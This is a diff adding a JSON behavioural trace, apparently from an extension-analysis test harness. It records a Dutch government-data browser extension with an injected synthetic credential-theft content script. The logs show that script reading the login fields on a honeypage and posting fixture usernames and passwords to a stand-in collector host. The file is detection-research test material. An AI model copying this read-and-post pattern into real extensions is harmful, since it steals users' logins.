@@ -1,0 +1,662 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "acc-amo@iwize.nl",
+    "name": "Accelerate Brondata",
+    "version": "2.5.1"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T15:27:51Z",
+    "duration_s": 16.28,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "content/content.js",
+        "content/actions.js",
+        "content/helpers/utils.js",
+        "content/crypto.js",
+        "content/templateMatching.js",
+        "content/fetchBlob.js",
+        "content/downloadPdfByClick.js",
+        "content/fetchJson.js",
+        "content/interceptMoh.js",
+        "content/fetchJsonWithAuthHeader.js",
+        "content/requestor-content.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 52987,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      },
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      },
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 82,
+        "body_preview": "{\"u\":\"test.user@example.test\",\"p\":\"Fixture-Passw0rd!\",\"o\":\"http://honeypage.test\"}"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "name": "Accelerate Brondata",
+    "description": "De extensie is nodig om voor jouw inventarisatie de benodigde gegevens op te halen bij verschillende overheidsinstanties.",
+    "version": "2.5.1",
+    "content_security_policy": "script-src 'self'; object-src 'self'",
+    "homepage_url": "https://hdconnect.nl/",
+    "applications": {
+      "gecko": {
+        "id": "acc-amo@iwize.nl",
+        "strict_min_version": "60.0"
+      }
+    },
+    "icons": {
+      "32": "resources/logo32X32.png",
+      "48": "resources/logo48X48.png",
+      "128": "resources/logo128X128.png"
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "https://iwize.nl/generic/*",
+          "https://*.aqopi.com/*",
+          "https://*.overheid.nl/*",
+          "https://*.mijnpensioenoverzicht.nl/*",
+          "https://*.uwv.nl/*",
+          "https://*.belastingdienst.nl/*",
+          "https://*.duo.nl/*",
+          "https://*.digid.nl/*"
+        ],
+        "run_at": "document_start",
+        "js": [
+          "content/content.js",
+          "content/actions.js",
+          "content/helpers/utils.js",
+          "content/crypto.js",
+          "content/templateMatching.js",
+          "content/fetchBlob.js",
+          "content/downloadPdfByClick.js",
+          "content/fetchJson.js"
+        ]
+      },
+      {
+        "matches": [
+          "https://*.overheid.nl/*"
+        ],
+        "run_at": "document_start",
+        "js": [
+          "content/interceptMoh.js"
+        ]
+      },
+      {
+        "matches": [
+          "https://mijn.duo.nl/*"
+        ],
+        "run_at": "document_start",
+        "js": [
+          "content/fetchJsonWithAuthHeader.js"
+        ]
+      },
+      {
+        "all_frames": true,
+        "matches": [
+          "https://iwize.nl/*"
+        ],
+        "run_at": "document_start",
+        "js": [
+          "content/requestor-content.js"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "permissions": [
+      "tabs",
+      "activeTab",
+      "cookies",
+      "webRequest",
+      "webNavigation",
+      "https://*.aqopi.com/*",
+      "https://iwize.nl/*",
+      "https://*.overheid.nl/*",
+      "https://*.mijnpensioenoverzicht.nl/*",
+      "https://*.uwv.nl/*",
+      "https://*.belastingdienst.nl/*",
+      "https://*.duo.nl/*",
+      "https://*.digid.nl/*",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "browser_action": {
+      "default_icon": "resources/logo32X32.png",
+      "default_title": "Accelerate"
+    },
+    "web_accessible_resources": [
+      "resources/logo80X80.png"
+    ],
+    "_extdrift_synthetic": {
+      "family": "credential_theft",
+      "obfuscated": true,
+      "evasion": false,
+      "collector": "http://d3t4-exfil2.test/ingest",
+      "send_mode": "post_json"
+    }
+  },
+  "network": [
+    {
+      "ts": 1.053,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 7,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 2.519,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 14,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 5.076,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 82,
+      "resource_type": "fetch",
+      "initiator": "content_script",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 21,
+      "t_wall": 1795793279077
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.053,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 2,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 1.053,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 4,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 1.053,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 3,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 1.053,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 6,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 1.053,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 5,
+      "t_wall": 1795793275054
+    },
+    {
+      "ts": 2.196,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 8,
+      "t_wall": 1795793276197
+    },
+    {
+      "ts": 2.519,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 9,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 2.519,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 11,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 2.519,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 10,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 2.519,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 13,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 2.519,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 12,
+      "t_wall": 1795793276520
+    },
+    {
+      "ts": 4.198,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 15,
+      "t_wall": 1795793278199
+    },
+    {
+      "ts": 5.075,
+      "extended": true,
+      "event": "query",
+      "target": "input[name=username]",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 16,
+      "t_wall": 1795793279076
+    },
+    {
+      "ts": 5.076,
+      "extended": true,
+      "event": "query",
+      "target": "input#password",
+      "method": "querySelector",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 17,
+      "t_wall": 1795793279077
+    },
+    {
+      "ts": 5.076,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 18,
+      "t_wall": 1795793279077
+    },
+    {
+      "ts": 5.076,
+      "event": "read",
+      "target": "input[name=username]",
+      "value_len": 22,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "text",
+        "name": "username",
+        "id": "",
+        "autocomplete": "username",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 19,
+      "t_wall": 1795793279077
+    },
+    {
+      "ts": 5.076,
+      "event": "read",
+      "target": "input#password",
+      "value_len": 17,
+      "origin": "http://honeypage.test",
+      "field": {
+        "tag": "input",
+        "type": "password",
+        "name": "password",
+        "id": "password",
+        "autocomplete": "",
+        "sensitive_mark": "",
+        "form_id": "login",
+        "form_has_password": true
+      },
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 20,
+      "t_wall": 1795793279077
+    },
+    {
+      "ts": 6.2,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 2,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz4y6c1-fxm69g",
+      "report_seq": 22,
+      "t_wall": 1795793280201
+    }
+  ],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.009,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz4y5ia-5oyip2",
+      "report_seq": 2,
+      "t_wall": 1795793272939
+    },
+    {
+      "ts": 0.01,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz4y5ia-5oyip2",
+      "report_seq": 3,
+      "t_wall": 1795793272940
+    },
+    {
+      "ts": 0.01,
+      "api": "browser.webRequest.onCompleted.addListener",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "urls"
+          ],
+          "urls": [
+            "https://iwize.nl/generic/*",
+            "https://*.aqopi.com/*",
+            "https://*.overheid.nl/*",
+            "https://*.mijnpensioenoverzicht.nl/*",
+            "https://*.uwv.nl/*",
+            "https://*.belastingdienst.nl/*",
+            "https://*.duo.nl/*",
+            "https://*.digid.nl/*"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz4y5ia-5oyip2",
+      "report_seq": 4,
+      "t_wall": 1795793272940
+    }
+  ]
+}
